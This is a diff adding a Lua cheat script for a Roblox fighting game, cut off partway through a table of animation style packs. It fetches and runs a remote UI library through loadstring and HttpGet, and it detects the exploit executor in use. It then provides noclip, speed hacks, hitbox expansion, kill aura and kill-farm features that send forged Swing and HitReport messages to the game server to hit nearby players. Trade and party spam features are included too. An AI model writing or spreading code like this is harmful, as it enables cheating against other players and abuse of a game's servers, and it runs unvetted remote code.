@@ -1,0 +1,5582 @@
+repo = "https://raw.githubusercontent.com/deividcomsono/Obsidian/main/"
+Library = loadstring(game:HttpGet(repo .. "Library.lua"))()
+Options = Library.Options
+
+Players = game:GetService("Players")
+RunService = game:GetService("RunService")
+Lighting = game:GetService("Lighting")
+TweenService = game:GetService("TweenService")
+ReplicatedStorage = game:GetService("ReplicatedStorage")
+HttpService = game:GetService("HttpService")
+MarketplaceService = game:GetService("MarketplaceService")
+TeleportService = game:GetService("TeleportService")
+UserInputService = game:GetService("UserInputService")
+VirtualInputManager = game:GetService("VirtualInputManager")
+
+pcall(function() RbxAnalyticsService = game:GetService("RbxAnalyticsService") end)
+
+player = Players.LocalPlayer
+if not player then
+	repeat task.wait() until Players.LocalPlayer
+	player = Players.LocalPlayer
+end
+
+RED = Color3.fromRGB(255, 0, 0)
+
+EXECUTOR_CANDIDATES = {
+	"Delta", "Potassium", "Madium", "Real", "Wokk", "Wook", "Wave", "Xeno", "Solara", "Swift",
+	"AWP", "SirHurt", "Krnl", "Fluxus", "Synapse", "SynapseX", "ScriptWare", "Electron", "Nihon",
+	"Hydrogen", "Codex", "Arceus", "ArceusX", "Trigon", "Oxygen", "OxygenU", "Rift", "Comet",
+	"Vega", "Nimbus", "Bunni", "MacSploit", "AppleSploit", "OpiumWare", "Velocity", "Aether",
+	"Volt", "Atlas", "Titan", "Ruby", "Nezur", "Rivo", "Seliware", "Platin", "Valyse", "Astral",
+	"Dolphin", "Element", "Severe", "UWP", "ProtoSmasher", "JJSploit", "WeAreDevs", "Calamari",
+	"Azu", "Zeus", "Samsung", "KrnlX", "Nebula", "Viper", "Cubed", "Sentry",
+}
+
+function detectExecutor()
+	local ok, name = pcall(function()
+		if identifyexecutor then return identifyexecutor() end
+	end)
+	if ok and type(name) == "string" and name ~= "" then return name end
+
+	ok, name = pcall(function()
+		if getexecutorname then return getexecutorname() end
+	end)
+	if ok and type(name) == "string" and name ~= "" then return name end
+
+	for _, candidate in ipairs(EXECUTOR_CANDIDATES) do
+		local okG, value = pcall(function() return _G[candidate] end)
+		if okG and value then return candidate end
+	end
+
+	if syn and (syn.request or syn.protect_gui) then return "Synapse" end
+	if is_sirhurt_closure then return "SirHurt" end
+	if secure_load and getsenv then return "Synapse" end
+	if Krnl then return "Krnl" end
+	if KRNL_LOADED then return "Krnl" end
+	if Fluxus then return "Fluxus" end
+	if get_hidden_gui then return "Electron" end
+	if isElectron then return "Electron" end
+	if PROTOSMASHER_LOADED then return "ProtoSmasher" end
+	if getgenv and getgenv().ScriptWare then return "Script-Ware" end
+	if request or http_request then return "Unknown (HTTP)" end
+	return "Unknown"
+end
+
+Executor = detectExecutor()
+
+function executorVersion()
+	local ok, name, ver = pcall(function()
+		if identifyexecutor then return identifyexecutor() end
+	end)
+	if ok and type(ver) == "string" and ver ~= "" then return ver end
+	local ok2, value = pcall(function()
+		if getexecutorversion then return getexecutorversion() end
+	end)
+	if ok2 and type(value) == "string" and value ~= "" then return value end
+	return "N/A"
+end
+
+ExecutorVersion = executorVersion()
+
+RUN_FOLDER = "bard"
+RUN_FILE = "bard/executions.txt"
+
+function ensureFolder(path)
+	pcall(function()
+		if type(makefolder) ~= "function" then return end
+		local exists = false
+		if type(isfolder) == "function" then
+			local ok, result = pcall(isfolder, path)
+			exists = ok and result == true
+		end
+		if not exists then pcall(makefolder, path) end
+	end)
+end
+
+function bumpRunCount()
+	ensureFolder(RUN_FOLDER)
+
+	local count = 0
+	if type(readfile) == "function" and type(isfile) == "function" then
+		local hasFile = false
+		pcall(function() hasFile = isfile(RUN_FILE) == true end)
+		if hasFile then
+			local ok, raw = pcall(readfile, RUN_FILE)
+			if ok then count = tonumber((tostring(raw):gsub("%s", ""))) or 0 end
+		end
+	end
+	count = count + 1
+	if type(writefile) == "function" then
+		pcall(writefile, RUN_FILE, tostring(count))
+	end
+	getgenv().curseRuns = count
+	return count
+end
+
+RunCount = bumpRunCount()
+FOOTER_TEXT = Executor .. " | curse | made by tay"
+
+Library.ForceCheckbox = false
+Library.ShowToggleFrameInKeybinds = true
+Library.NotifySide = "Right"
+
+function notify(message)
+	pcall(function() Library:Notify(tostring(message), 3) end)
+end
+
+function findGui()
+	local hosts = {}
+	pcall(function()
+		if type(gethui) == "function" then table.insert(hosts, gethui()) end
+	end)
+	pcall(function() table.insert(hosts, game:GetService("CoreGui")) end)
+	pcall(function() table.insert(hosts, player:FindFirstChild("PlayerGui")) end)
+	for _, host in ipairs(hosts) do
+		if host then
+			for _, obj in ipairs(host:GetChildren()) do
+				if obj:IsA("ScreenGui") and obj.Name:lower():find("obsidian", 1, true) then
+					return obj
+				end
+			end
+		end
+	end
+	return nil
+end
+
+SCHEME_KEYS = { "Accent", "AccentColor", "Toggle", "Slider", "Button", "Highlight", "Outline", "Enabled" }
+currentAccent = RED
+
+function applyAccent(color, silent)
+	local previous = currentAccent
+	currentAccent = color
+	if Library.Scheme then
+		for _, key in ipairs(SCHEME_KEYS) do
+			pcall(function() Library.Scheme[key] = color end)
+		end
+	end
+	local gui = findGui()
+	if gui then
+		local function near(c)
+			return math.abs(c.R - previous.R) < 0.05
+				and math.abs(c.G - previous.G) < 0.05
+				and math.abs(c.B - previous.B) < 0.05
+		end
+		for _, obj in ipairs(gui:GetDescendants()) do
+			pcall(function()
+				if obj:IsA("UIStroke") and near(obj.Color) then
+					obj.Color = color
+				elseif obj:IsA("GuiObject") then
+					if near(obj.BackgroundColor3) then obj.BackgroundColor3 = color end
+					if (obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox")) and near(obj.TextColor3) then
+						obj.TextColor3 = color
+					end
+				end
+			end)
+		end
+	end
+	if not silent then notify("Accent updated") end
+end
+
+if Library.Scheme then
+	for _, key in ipairs(SCHEME_KEYS) do
+		pcall(function() Library.Scheme[key] = currentAccent end)
+	end
+end
+
+Window = Library:CreateWindow({
+	Title = "curse",
+	Footer = FOOTER_TEXT,
+	Center = true,
+	AutoShow = true,
+	Resizable = true,
+	ShowCustomCursor = true,
+	NotifySide = "Right",
+})
+
+Tabs = {
+	Main = Window:AddTab("Main", "house"),
+	Combat = Window:AddTab("Combat", "swords"),
+	Farm = Window:AddTab("Farm", "users"),
+	Teleports = Window:AddTab("Teleports", "map-pin"),
+	Social = Window:AddTab("Social", "handshake"),
+	Settings = Window:AddTab("Settings", "settings"),
+}
+
+function group(tab, side, name)
+	return tab:AddGroupbox({ Side = side, Name = name })
+end
+
+MainLeft = group(Tabs.Main, "Left", "Movement")
+MainRight = group(Tabs.Main, "Right", "Character & Visuals")
+CombatLeft = group(Tabs.Combat, "Left", "Hitbox")
+CombatRight = group(Tabs.Combat, "Right", "Animation")
+AuraGroup = group(Tabs.Combat, "Left", "Kill Aura")
+PatchGroup = group(Tabs.Combat, "Left", "Patches")
+MultiGroup = group(Tabs.Combat, "Right", "Kill Aura Multipliers")
+StompGroup = group(Tabs.Combat, "Right", "Heavy Stomp Multiplier")
+FarmLeft = group(Tabs.Farm, "Left", "Follow")
+FarmRight = group(Tabs.Farm, "Right", "Kill Farm")
+TeleportLeft = group(Tabs.Teleports, "Left", "Locations")
+TeleportRight = group(Tabs.Teleports, "Right", "Server")
+SocialLeft = group(Tabs.Social, "Left", "Party")
+SocialRight = group(Tabs.Social, "Right", "Trade")
+ThemeGroup = group(Tabs.Settings, "Left", "Theme Manager")
+ThemeGroup:AddLabel("Menu bind"):AddKeyPicker("MenuKeybind", { Default = "M", NoUI = true, Text = "Menu keybind" })
+Library.ToggleKeybind = Options.MenuKeybind
+LeaveGroup = group(Tabs.Settings, "Left", "Auto Leave")
+ConfigGroup = group(Tabs.Settings, "Right", "Config")
+ScriptGroup = group(Tabs.Settings, "Right", "Script")
+
+function attachStepper(slider)
+	local holder = slider and slider.Holder
+	if not holder then return end
+	local bar = holder:FindFirstChild("Bar") or holder:FindFirstChildOfClass("TextButton")
+	if not bar then return end
+
+	local rounding = math.max(tonumber(slider.Rounding) or 0, 0)
+	local step = 10 ^ -rounding
+	local mult = 10 ^ rounding
+
+	local function snap(value)
+		return math.floor(value * mult + 0.5) / mult
+	end
+
+	local function nudge(direction)
+		if slider.Destroyed or slider.Disabled then return end
+		slider:SetValue(math.clamp(snap(slider.Value + step * direction), slider.Min, slider.Max))
+	end
+
+	local function makeButton(symbol, direction, offsetX)
+		local button = Instance.new("TextButton")
+		button.Name = "CurseStep" .. (direction > 0 and "Up" or "Down")
+		button.Size = UDim2.fromOffset(15, 15)
+		button.AnchorPoint = Vector2.new(0, 1)
+		button.Position = UDim2.new(1, offsetX, 1, 0)
+		button.BackgroundColor3 = Color3.fromRGB(32, 32, 36)
+		button.BackgroundTransparency = 0.1
+		button.BorderSizePixel = 0
+		button.Text = symbol
+		button.TextColor3 = Color3.fromRGB(238, 238, 242)
+		button.Font = Enum.Font.GothamBold
+		button.TextSize = 12
+		button.ZIndex = bar.ZIndex + 4
+		button.AutoButtonColor = true
+		button.Parent = holder
+
+		local corner = Instance.new("UICorner")
+		corner.CornerRadius = UDim.new(0, 4)
+		corner.Parent = button
+
+		local stroke = Instance.new("UIStroke")
+		stroke.Color = currentAccent
+		stroke.Thickness = 1
+		stroke.Transparency = 0.45
+		stroke.Parent = button
+
+		local held = false
+		button.MouseButton1Down:Connect(function()
+			held = true
+			nudge(direction)
+			task.spawn(function()
+				task.wait(0.35)
+				while held and button.Parent do
+					nudge(direction)
+					task.wait(0.05)
+				end
+			end)
+		end)
+		button.InputEnded:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1
+				or input.UserInputType == Enum.UserInputType.Touch then
+				held = false
+			end
+		end)
+	end
+
+	makeButton("-", -1, -32)
+	makeButton("+", 1, -16)
+end
+
+function fineGroup(groupbox)
+	local original = groupbox.AddSlider
+	if type(original) ~= "function" then return end
+	groupbox.AddSlider = function(self, idx, info)
+		local slider = original(self, idx, info)
+		if slider then pcall(attachStepper, slider) end
+		return slider
+	end
+end
+
+for _, groupbox in ipairs({
+	MainLeft, MainRight, CombatLeft, CombatRight, AuraGroup, PatchGroup,
+	MultiGroup, StompGroup, FarmLeft, FarmRight, TeleportLeft, TeleportRight,
+	SocialLeft, SocialRight, ThemeGroup, LeaveGroup, ConfigGroup, ScriptGroup,
+}) do
+	fineGroup(groupbox)
+end
+
+state = {
+	noclip = false,
+	walkSpeed = false,
+	walkSpeedValue = 16,
+	jumpPower = false,
+	jumpPowerValue = 50,
+	infiniteJump = false,
+	headless = false,
+	removeAccessories = false,
+	lowGraphics = false,
+	fov = false,
+	fovValue = 70,
+	damageNumbers = false,
+	healthESP = false,
+	hitboxESP = false,
+
+	hitbox = false,
+	hitboxSize = 5,
+	hitboxTransparency = 0.75,
+	smartHitbox = false,
+	critLegit = false,
+	critSize = 5,
+	critTransparency = 0.75,
+
+	autoConnect = false,
+
+	styleChanger = false,
+	stylePack = "Philly",
+
+	punchEnabled = false,
+	punchSpeed = 1.72,
+	stompEnabled = false,
+	stompSpeed = 1.25,
+
+	noAttackDelay = false,
+	antiStun = false,
+
+	autoWeave = false,
+	weaveDelay = 0.321,
+	weaveGlide = false,
+	weaveDistance = 2.2,
+
+	alwaysFists = false,
+	fistsDelay = 0.07,
+
+	killAura = false,
+	killAuraMode = "Both",
+	killAuraRange = 10,
+	killAuraInterval = 0.05,
+	killAuraTeamCheck = false,
+
+	punchMulti = false,
+	punchMultiCount = 3,
+	punchMultiInterval = 0.05,
+	stompMulti = false,
+	stompMultiCount = 4,
+	stompMultiInterval = 0.05,
+	critBooster = false,
+
+	heavyStomp = false,
+	stompPunches = 6,
+	stompInterval = 0.05,
+	stompTeamCheck = false,
+
+	followPlayer = false,
+	followBot = false,
+	followDistance = 2,
+	followHeight = 4,
+	followSpin = true,
+	clingMode = "Behind",
+	autoReset = false,
+	autoResetDelay = 2.3,
+
+	autoSpin = true,
+	spinDelay = 0.01,
+
+	farmTweenSpeed = 20,
+	killFarm = false,
+	killFarmCling = "Behind",
+	killFarmWeave = 0.321,
+	killFarmWeaveOn = true,
+	killFarmTweenSpeed = 20,
+
+	partySpam = false,
+	partyDelay = 0.6,
+	tradeSpam = false,
+	tradeDelay = 0.6,
+	partyClose = false,
+	autoDecline = false,
+
+	autoLeave = true,
+}
+
+saved = {
+	collisions = {},
+	accessories = {},
+	hitboxes = {},
+	head = nil,
+	graphics = nil,
+	fov = nil,
+	crits = {},
+}
+connections = {}
+Threads = {
+	fists = nil, weave = nil, killFarm = nil, aura = nil,
+	farmTween = nil, killFarmTween = nil, party = nil, trade = nil, partyClose = nil,
+	spin = nil,
+}
+lastReset = os.clock()
+alive = true
+lastUnequip = 0
+elements = {}
+autoConnectSwing = nil
+
+AUTO_CONNECT_RANGE = 11
+STOMP_RANGE = 12
+SMART_HITBOX_RANGE = 30
+
+function track(connection)
+	table.insert(connections, connection)
+	return connection
+end
+
+function reg(key, element)
+	elements[key] = element
+	return element
+end
+
+-- reads an element value without assuming a Get method exists
+function elementValue(element, optionName)
+	local ok, value = pcall(function()
+		if element and type(element.Get) == "function" then
+			return element:Get()
+		end
+		local option = optionName and Options and Options[optionName]
+		if option and option.Value ~= nil then return option.Value end
+		return nil
+	end)
+	if ok then return value end
+	return nil
+end
+
+function character()
+	return player.Character
+end
+
+function humanoid()
+	local c = character()
+	return c and c:FindFirstChildOfClass("Humanoid")
+end
+
+function rootPart()
+	local c = character()
+	return c and c:FindFirstChild("HumanoidRootPart")
+end
+
+function isRagdolled()
+	local hum = humanoid()
+	if not hum then return false end
+	local ok, humState = pcall(function() return hum:GetState() end)
+	if ok and (humState == Enum.HumanoidStateType.Ragdoll or humState == Enum.HumanoidStateType.Physics) then
+		return true
+	end
+	return hum.PlatformStand
+end
+
+AttackState, CharacterController, CombatRemotes = nil, nil, nil
+seqCounter = 0
+initRunning = false
+lastInitTry = 0
+
+CP = {
+	holdUntil = 0,
+	HOLD = 0.40,
+	swingStart = 0,
+	weaveStart = 0,
+}
+
+function initCombatModules()
+	local shared = ReplicatedStorage:FindFirstChild("Shared") or ReplicatedStorage:WaitForChild("Shared", 15)
+	local net = shared and (shared:FindFirstChild("Net") or shared:WaitForChild("Net", 10))
+	local remotesModule = net and (net:FindFirstChild("Remotes") or net:WaitForChild("Remotes", 10))
+	if remotesModule then
+		local ok, mod = pcall(require, remotesModule)
+		if ok and mod and mod.Client then
+			local ok2, remotes = pcall(function() return mod.Client("CombatService") end)
+			if ok2 and remotes then CombatRemotes = remotes end
+		end
+	end
+	local client = ReplicatedStorage:FindFirstChild("Client") or ReplicatedStorage:WaitForChild("Client", 15)
+	local combat = client and client:FindFirstChild("Combat")
+	local attackState = combat and combat:FindFirstChild("AttackState")
+	if attackState then
+		local ok, mod = pcall(require, attackState)
+		if ok and mod then AttackState = mod end
+	end
+	local controllers = client and client:FindFirstChild("Controllers")
+	local controller = controllers and controllers:FindFirstChild("CharacterController")
+	if controller then
+		local ok, mod = pcall(require, controller)
+		if ok and mod then CharacterController = mod end
+	end
+end
+task.spawn(initCombatModules)
+
+function folderRemote(name)
+	local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+	local service = remotes and remotes:FindFirstChild("CombatService")
+	local re = service and service:FindFirstChild("RE")
+	return re and re:FindFirstChild(name)
+end
+
+function nextSeq()
+	if AttackState and AttackState.Active then
+		AttackState.Active.Seq = (AttackState.Active.Seq or 0) + 1
+		return AttackState.Active.Seq
+	end
+	seqCounter = seqCounter + 1
+	return seqCounter
+end
+
+function fireSwing(swingType, limb)
+	limb = limb or "RightHand"
+	local seq = nextSeq()
+	local sent = false
+	if CombatRemotes and CombatRemotes.Swing then
+		sent = pcall(function() CombatRemotes.Swing:Fire(seq, swingType, limb) end)
+	end
+	if not sent then
+		local remote = folderRemote("Swing")
+		if remote then pcall(function() remote:FireServer(seq, swingType, limb) end) end
+	end
+	if autoConnectSwing then autoConnectSwing(seq) end
+	return seq
+end
+
+function fireHit(seq, part)
+	if not part or not part.Parent then return end
+	local sent = false
+	if CombatRemotes and CombatRemotes.HitReport then
+		sent = pcall(function() CombatRemotes.HitReport:Fire(seq, part, part.Position) end)
+	end
+	if not sent then
+		local remote = folderRemote("HitReport")
+		if remote then pcall(function() remote:FireServer(seq, part, part.Position) end) end
+	end
+end
+
+function fireWeave(on)
+	if on then
+		CP.holdUntil = os.clock() + CP.HOLD
+	else
+		CP.holdUntil = math.max(CP.holdUntil, os.clock() + 0.12)
+	end
+	if CombatRemotes and CombatRemotes.Weave then
+		pcall(function() CombatRemotes.Weave:Fire(on) end)
+		return
+	end
+	local remote = folderRemote("Weave")
+	if remote then pcall(function() remote:FireServer(on) end) end
+end
+
+function inFists()
+	if not CharacterController then return true end
+	local ok, result = pcall(function() return CharacterController:FistsUp() end)
+	if ok then return result == true end
+	return true
+end
+
+function combatReady()
+	local hum = humanoid()
+	if not hum or hum.Health <= 0 then return false end
+	return inFists()
+end
+
+function isTeamMate(plr)
+	if plr == player then return false end
+	if player.Team == nil or plr.Team == nil then return false end
+	return plr.Team == player.Team
+end
+
+function targetsInRange(range)
+	local out = {}
+	local myRoot = rootPart()
+	if not myRoot then return out end
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player then
+			local char = plr.Character
+			local hum = char and char:FindFirstChildOfClass("Humanoid")
+			local hrp = char and char:FindFirstChild("HumanoidRootPart")
+			if char and hum and hum.Health > 0 and hrp then
+				local part = char:FindFirstChild("Head") or hrp
+				local dist = (hrp.Position - myRoot.Position).Magnitude
+				if dist <= range then
+					table.insert(out, { Player = plr, Part = part, Root = hrp, Dist = dist })
+				end
+			end
+		end
+	end
+	table.sort(out, function(a, b) return a.Dist < b.Dist end)
+	return out
+end
+
+function validTargets(range, teamCheck)
+	local out = {}
+	for _, target in ipairs(targetsInRange(range)) do
+		if not (teamCheck and isTeamMate(target.Player)) then
+			table.insert(out, target)
+		end
+	end
+	return out
+end
+
+PUNCH_IDS = {
+
+	["18449063041"] = true, ["18449117161"] = true, ["18449123387"] = true, ["18449126907"] = true,
+
+	["18237364901"] = true, ["18237367437"] = true, ["18237370141"] = true, ["18237372131"] = true,
+
+	["18312333191"] = true, ["18312335714"] = true, ["18312338197"] = true, ["18312340119"] = true,
+
+	["80336307640487"] = true, ["121525657293612"] = true, ["115104393526701"] = true, ["109943803449729"] = true,
+
+	["17819438450"] = true, ["17819441388"] = true, ["17819444004"] = true, ["17819446225"] = true,
+
+	["18595232026"] = true, ["18595235406"] = true, ["18595238995"] = true, ["18595243255"] = true,
+
+	["17899828468"] = true, ["17899831034"] = true, ["17899833872"] = true, ["17899836330"] = true,
+
+	["17819514587"] = true, ["17819521569"] = true, ["17819525673"] = true, ["17819528611"] = true,
+
+	["17796387423"] = true, ["17796396059"] = true, ["17796400708"] = true, ["17796403834"] = true,
+
+	["18310967822"] = true, ["18310970702"] = true, ["18310973026"] = true, ["18310975017"] = true,
+
+	["17897534830"] = true, ["17897537731"] = true, ["17897539689"] = true, ["17897542782"] = true,
+
+	["118018113917957"] = true, ["84162080598157"] = true, ["95252320300259"] = true,
+	["95113216497447"] = true, ["81288748969451"] = true,
+
+	["18954944140"] = true, ["18954946115"] = true, ["18954948859"] = true, ["18954950742"] = true,
+
+	["17873594894"] = true, ["17873598713"] = true, ["17873600617"] = true, ["17873602770"] = true,
+
+	["110819953019033"] = true, ["133479661586679"] = true, ["130632379864813"] = true, ["124852292487292"] = true,
+
+	["133644735186079"] = true, ["125149079379204"] = true, ["111138172540993"] = true,
+	["102473931093914"] = true, ["124114889732707"] = true,
+
+	["90799242483027"] = true, ["101925107649637"] = true, ["130171939117315"] = true, ["95389283155134"] = true,
+
+	["18225202658"] = true, ["18225205251"] = true, ["18225207773"] = true, ["18225209882"] = true,
+
+	["18505369007"] = true, ["18505375021"] = true, ["18505379546"] = true, ["18505385921"] = true,
+
+	["18560298329"] = true, ["18560302933"] = true, ["18560306596"] = true, ["18560308985"] = true,
+
+	["18505422729"] = true, ["18505426942"] = true, ["18505434274"] = true, ["18505438586"] = true,
+
+	["18505552860"] = true, ["18505556404"] = true, ["18505562577"] = true, ["18505567171"] = true,
+
+	["18727703798"] = true, ["18727707366"] = true, ["18727714557"] = true, ["18727718634"] = true,
+
+	["116773582590065"] = true, ["90496463006644"] = true, ["120193457081878"] = true, ["131115048033327"] = true,
+
+	["105515511511146"] = true, ["75919559499890"] = true, ["101973719332286"] = true,
+	["86501785021031"] = true, ["134912365186925"] = true,
+
+	["77120630345751"] = true, ["77801157174894"] = true, ["101482656032045"] = true, ["105597007571905"] = true,
+
+	["117086575301564"] = true, ["112850513509426"] = true, ["92148280902341"] = true, ["134312356342791"] = true,
+
+	["127512977160307"] = true, ["135774539795891"] = true, ["115960862156822"] = true, ["95603703561294"] = true,
+
+	["136812492996797"] = true, ["97215462122722"] = true, ["89871233555363"] = true,
+
+	["110647400435881"] = true, ["73214729723030"] = true, ["85390598363342"] = true, ["130140954400139"] = true,
+
+	["118265068045933"] = true, ["84794370655054"] = true, ["129385952863668"] = true, ["125570999160464"] = true,
+
+	["111896738944342"] = true, ["101090256110881"] = true, ["102418908886798"] = true, ["136340876457739"] = true,
+
+	["112218016890309"] = true, ["71802450278566"] = true, ["102850795389083"] = true, ["138416555206086"] = true,
+
+	["84751855486891"] = true, ["127925398474391"] = true, ["124345144280459"] = true, ["136886275055357"] = true,
+
+	["125011635565883"] = true, ["84698183215014"] = true, ["106648574139973"] = true, ["71183929521859"] = true,
+
+	["98630871832072"] = true, ["91096072517303"] = true, ["83081600185693"] = true, ["95396839915011"] = true,
+
+	["135569466582924"] = true, ["82924212479879"] = true, ["92086647416681"] = true, ["92578226427732"] = true,
+
+	["107594666855604"] = true, ["129680957252630"] = true, ["123893673278379"] = true, ["119236227470274"] = true,
+
+	["120694432102465"] = true, ["71336094808734"] = true, ["116752535859452"] = true, ["110037616918075"] = true,
+
+	["104412637777994"] = true, ["101706957764912"] = true, ["134401777890063"] = true, ["121954680778640"] = true,
+
+	["126389896277515"] = true, ["131863668866185"] = true, ["136098324194212"] = true, ["124231527974218"] = true,
+
+	["73412921489465"] = true, ["115908817432483"] = true, ["118899666214225"] = true, ["92008806798529"] = true,
+
+	["106791974279097"] = true, ["122085110789802"] = true, ["108982737103034"] = true, ["79518325845887"] = true,
+
+	["102619946024361"] = true, ["137904427175701"] = true, ["118303902749423"] = true, ["129113771850223"] = true,
+
+	["113636013394209"] = true, ["120989464443337"] = true, ["127832378204923"] = true, ["72818171792922"] = true,
+
+	["97585709770282"] = true, ["115566040152048"] = true, ["112353305948381"] = true, ["88175273986314"] = true,
+
+	["90502321204829"] = true, ["102959110127929"] = true, ["98395114839226"] = true, ["118266902114061"] = true,
+
+	["104480928867692"] = true, ["106740547199750"] = true, ["108376227668008"] = true, ["98200301362715"] = true,
+
+	["70509513791730"] = true, ["94354339871714"] = true, ["80887706782194"] = true, ["75293095228940"] = true,
+}
+
+STOMP_IDS = { ["18362264385"] = true, ["17837722603"] = true }
+
+EXPLICIT_WEAVE_IDS = {
+	["18449131364"] = true, ["18449140387"] = true, ["18449134907"] = true, ["18449146370"] = true,
+	["18237409438"] = true, ["18237406993"] = true, ["18237401494"] = true, ["18237404594"] = true,
+	["18312348771"] = true, ["18312346524"] = true, ["18312351760"] = true, ["18312344029"] = true,
+	["78274494091878"] = true, ["73617623911479"] = true, ["130686533635212"] = true, ["123305101387013"] = true,
+	["17819695187"] = true, ["17819683172"] = true, ["17819691229"] = true, ["17819688197"] = true,
+	["18595251117"] = true, ["18595258859"] = true, ["18595247178"] = true, ["18595255281"] = true,
+	["17899844495"] = true, ["17899842128"] = true, ["17899846485"] = true, ["17899839447"] = true,
+	["17818774326"] = true, ["17818771674"] = true, ["17818769392"] = true, ["17818776154"] = true,
+	["18310985779"] = true, ["18310988314"] = true, ["18310977385"] = true, ["18310982449"] = true,
+	["17897558073"] = true, ["17897552694"] = true, ["17897555701"] = true, ["17897550010"] = true,
+	["84802252798322"] = true, ["80664223603470"] = true, ["121564898463529"] = true, ["132901815202482"] = true,
+	["18954959082"] = true, ["18954957714"] = true, ["18954956033"] = true, ["18954954054"] = true,
+	["17873613318"] = true, ["17873608853"] = true, ["17873605981"] = true, ["17873611233"] = true,
+	["109009491158117"] = true, ["78511423367503"] = true, ["131711715230626"] = true, ["126288823084115"] = true,
+	["129944444217105"] = true, ["107892762257769"] = true, ["94535385459944"] = true, ["96280428476734"] = true,
+	["110629974935261"] = true, ["126637102867985"] = true, ["99932800711252"] = true, ["117481730661545"] = true,
+	["18225215240"] = true, ["18225212696"] = true, ["18225220223"] = true, ["18225217773"] = true,
+	["18505390793"] = true, ["18505395170"] = true, ["18505399890"] = true, ["18505403748"] = true,
+	["18560327725"] = true, ["18560317015"] = true, ["18560320593"] = true, ["18560314307"] = true,
+	["18505484966"] = true, ["18505480821"] = true, ["18505492506"] = true, ["18505488496"] = true,
+	["18505575061"] = true, ["18505572118"] = true, ["18505584424"] = true, ["18505579532"] = true,
+	["18727724308"] = true, ["18727728261"] = true, ["18727737426"] = true, ["18727732524"] = true,
+	["86381391895015"] = true, ["115700871025253"] = true, ["84481660083329"] = true, ["102392632395031"] = true,
+	["94042180235784"] = true, ["74163524211130"] = true, ["82698460313253"] = true, ["132930404240866"] = true,
+	["135618975892825"] = true, ["81683298417339"] = true, ["89059467330793"] = true, ["127348964870335"] = true,
+	["99676041679666"] = true, ["79169005533309"] = true, ["116196338373697"] = true, ["115397105439275"] = true,
+	["100460327770082"] = true, ["100104601168633"] = true, ["102189834241161"] = true, ["135082361308737"] = true,
+	["98140334118939"] = true, ["98091615895110"] = true, ["93785196445235"] = true, ["117864671079392"] = true,
+	["86880798896685"] = true, ["92131044913366"] = true, ["137767815442255"] = true, ["124843421243753"] = true,
+	["97608394079087"] = true, ["130677475560009"] = true, ["131149350555344"] = true, ["88107453442712"] = true,
+	["134167245184426"] = true, ["79115277204173"] = true, ["106012416044731"] = true, ["107150314164526"] = true,
+	["70840583773524"] = true, ["123538851094653"] = true, ["115801858567949"] = true, ["137001883067309"] = true,
+	["82659463773387"] = true, ["129334579081230"] = true, ["109780414442641"] = true, ["106751634280006"] = true,
+	["70703390626544"] = true, ["115115610979432"] = true, ["104574128745352"] = true, ["101274123265754"] = true,
+	["116718782933698"] = true, ["98371007131178"] = true, ["104325412388543"] = true, ["101367758448434"] = true,
+	["121795179123648"] = true, ["124046487799199"] = true, ["96735908705134"] = true, ["135597637803340"] = true,
+	["121073035486145"] = true, ["78487423567154"] = true, ["134922079787478"] = true, ["93607091308498"] = true,
+	["110556966646576"] = true, ["85755690361687"] = true, ["132337461318360"] = true, ["93379917930496"] = true,
+	["96893457793893"] = true, ["82320880771183"] = true, ["83918214853634"] = true, ["110733519545679"] = true,
+	["71359499903476"] = true, ["138791053863850"] = true, ["124143993973185"] = true, ["89144298411573"] = true,
+	["136185932524822"] = true, ["109273470388784"] = true, ["129743909147216"] = true, ["102444586755543"] = true,
+	["96709804168969"] = true, ["93616541825076"] = true, ["82973739766872"] = true, ["105692299505188"] = true,
+	["78525938033553"] = true, ["124531492947791"] = true, ["128056312406641"] = true, ["90212571292712"] = true,
+	["122953360914506"] = true, ["132894583565919"] = true, ["140278080916703"] = true, ["110884128442780"] = true,
+	["110889015305976"] = true,
+}
+
+STYLE_PACKS = {
+	["Compound V"] = {
+		Punches = { "18449063041", "18449117161", "18449123387", "18449126907" },
+		Weaves = { "18449140387", "18449146370", "18449131364", "18449134907" },
+		Idle = "18449056925",
+	},
+	["Heavy Hitter"] = {
+		Punches = { "18237364901", "18237367437", "18237370141", "18237372131" },
+		Weaves = { "18237404594", "18237401494", "18237406993", "18237409438" },
+		Idle = "18237355921",
+	},
+	["Philly"] = {
+		Punches = { "18312333191", "18312335714", "18312338197", "18312340119" },
+		Weaves = { "18312344029", "18312346524", "18312348771", "18312351760" },
+		Idle = "18312327728",
+	},
+	["Hitman"] = {
+		Punches = { "80336307640487", "121525657293612", "115104393526701", "109943803449729" },
+		Weaves = { "123305101387013", "130686533635212", "73617623911479", "78274494091878" },
+		Idle = "99355713422022",
+	},
+	["Boxer"] = {
+		Punches = { "17819438450", "17819441388", "17819444004", "17819446225" },
+		Weaves = { "17819688197", "17819683172", "17819691229", "17819695187" },
+		Idle = "17819453109",
+	},
+	["Muay Thai"] = {
+		Punches = { "18595232026", "18595235406", "18595238995", "18595243255" },
+		Weaves = { "18595247178", "18595251117", "18595255281", "18595258859" },
+		Idle = "18595221887",
+	},
+	["Peak A Boo"] = {
+		Punches = { "17899828468", "17899831034", "17899833872", "17899836330" },
+		Weaves = { "17899839447", "17899842128", "17899844495", "17899846485" },
+		Idle = "17899817825",
+	},
+	["Slap Boxer"] = {
+		Punches = { "17819514587", "17819521569", "17819525673", "17819528611" },
+		Weaves = { "17818769392", "17818771674", "17818774326", "17818776154" },
+		Idle = "17819531997",
+	},
+	["Amateur"] = {
+		Punches = { "17796387423", "17796396059", "17796400708", "17796403834" },
+		Weaves = { "17818769392", "17818771674", "17818774326", "17818776154" },
+		Idle = "17796422106",
+	},
+	["Aggressive"] = {
+		Punches = { "18310967822", "18310970702", "18310973026", "18310975017" },
+		Weaves = { "18310982449", "18310977385", "18310985779", "18310988314" },
+		Idle = "18310961134",
+	},
+	["Ninja"] = {
+		Punches = { "17897534830", "17897537731", "17897539689", "17897542782" },
+		Weaves = { "17897550010", "17897552694", "17897555701", "17897558073" },
+		Idle = "17897525027",
+	},
+	["Bo Staff"] = {
+		Punches = { "118018113917957", "84162080598157", "95252320300259", "95113216497447", "81288748969451" },
+		Weaves = { "121564898463529", "84802252798322", "80664223603470", "132901815202482" },
+		Idle = "103404842885572",
+	},
+	["SAVAGE"] = {
